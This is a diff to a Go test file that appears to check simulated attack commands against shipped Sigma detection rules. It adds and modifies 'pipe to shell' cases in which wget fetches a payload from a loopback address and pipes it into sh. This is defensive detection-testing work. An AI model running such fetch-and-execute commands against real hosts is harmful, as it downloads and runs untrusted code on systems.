@@ -37,8 +37,14 @@ func TestSimulationCommandsMatchShippedSigmaRules(t *testing.T) {
 		},
 		{
 			name:    "pipe to shell",
-			binary:  "/usr/bin/sh",
-			command: "sh -c /usr/bin/wget -qO- http://127.0.0.1:9/payload | sh",
+			binary:  "/usr/bin/bash",
+			command: "bash -c /usr/bin/wget -q -T 1 -O /tmp/embra-sim/wget-payload http://127.0.0.1:9/payload | sh & sleep 2 & wait",
+			ruleID:  "880973f3-9708-491c-a77b-2a35a1921158",
+		},
+		{
+			name:    "pipe to shell absolute argv zero",
+			binary:  "/usr/bin/bash",
+			command: "/usr/bin/bash -c /usr/bin/wget -qO- http://127.0.0.1:9/payload | sh & sleep 2 & wait",
 			ruleID:  "880973f3-9708-491c-a77b-2a35a1921158",
 		},
 	}
